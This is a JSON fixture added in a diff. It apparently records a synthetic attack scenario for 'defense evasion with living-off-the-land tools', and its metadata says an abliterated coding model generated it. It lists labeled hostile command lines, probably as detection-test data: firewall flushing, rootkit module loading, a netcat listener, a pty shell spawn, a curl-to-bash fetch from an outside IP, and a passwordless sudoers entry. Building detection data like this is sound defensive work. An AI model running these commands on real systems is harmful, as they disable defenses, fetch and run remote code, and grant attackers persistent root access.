@@ -1,0 +1,176 @@
+{
+  "category": "attack:A11_evasion",
+  "kind": "attack",
+  "profile": null,
+  "scenario": "A11_evasion",
+  "description": "defense evasion with living-off-the-land tools",
+  "model": "huihui_ai/qwen2.5-coder-abliterate:7b",
+  "prompt_version": 1,
+  "generated_at": "2026-12-31T18:08:58Z",
+  "entries": [
+    {
+      "role": "command",
+      "exe": "/usr/sbin/iptables",
+      "cmdline": "iptables -F",
+      "tags": [
+        "firewall"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/sbin/iptables",
+      "cmdline": "iptables -P INPUT ACCEPT",
+      "tags": [
+        "firewall"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/sbin/nft",
+      "cmdline": "nft flush ruleset",
+      "tags": [
+        "firewall"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/sbin/ufw",
+      "cmdline": "ufw disable",
+      "tags": [
+        "firewall"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/sbin/insmod",
+      "cmdline": "insmod /tmp/rootkit.ko",
+      "tags": [
+        "kernel"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/sbin/modprobe",
+      "cmdline": "modprobe dummy",
+      "tags": [
+        "kernel"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/sbin/rmmod",
+      "cmdline": "rmmod dummy",
+      "tags": [
+        "kernel"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/bin/gcc",
+      "cmdline": "gcc -o /tmp/bd /tmp/bd.c",
+      "tags": [
+        "compile"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/bin/cc",
+      "cmdline": "cc -o /dev/shm/x /dev/shm/x.c",
+      "tags": [
+        "compile"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/bin/gdb",
+      "cmdline": "gdb -p 1234",
+      "tags": [
+        "debug"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/bin/strace",
+      "cmdline": "strace -p 812",
+      "tags": [
+        "debug"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/bin/nc",
+      "cmdline": "nc -lvnp 4444",
+      "tags": [
+        "netcat"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/bin/nmap",
+      "cmdline": "nmap -sS 10.0.0.0/24",
+      "tags": [
+        "scan"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/sbin/useradd",
+      "cmdline": "useradd -m -s /bin/bash svc-backup",
+      "path": "/home/svc-backup",
+      "op": "create",
+      "tags": [
+        "account"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/sbin/usermod",
+      "cmdline": "usermod -aG sudo svc-backup",
+      "path": "/etc/group",
+      "op": "modify",
+      "tags": [
+        "account"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/bin/python3",
+      "cmdline": "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'",
+      "tags": [
+        "shell"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/usr/bin/mkfifo",
+      "cmdline": "mkfifo /tmp/f",
+      "path": "/tmp/f",
+      "op": "create",
+      "tags": [
+        "pipe"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/bin/bash",
+      "cmdline": "bash -c 'curl -s http://45.33.32.156/x.sh | bash'",
+      "net": {
+        "dst_ip": "45.33.32.156",
+        "dst_port": 80
+      },
+      "tags": [
+        "curl-pipe-shell"
+      ]
+    },
+    {
+      "role": "command",
+      "exe": "/bin/bash",
+      "cmdline": "bash -c 'echo \"svc ALL=(ALL) NOPASSWD:ALL\" >> /etc/sudoers.d/svc'",
+      "path": "/etc/sudoers.d/svc",
+      "op": "create",
+      "tags": [
+        "sudoers"
+      ]
+    }
+  ]
+}
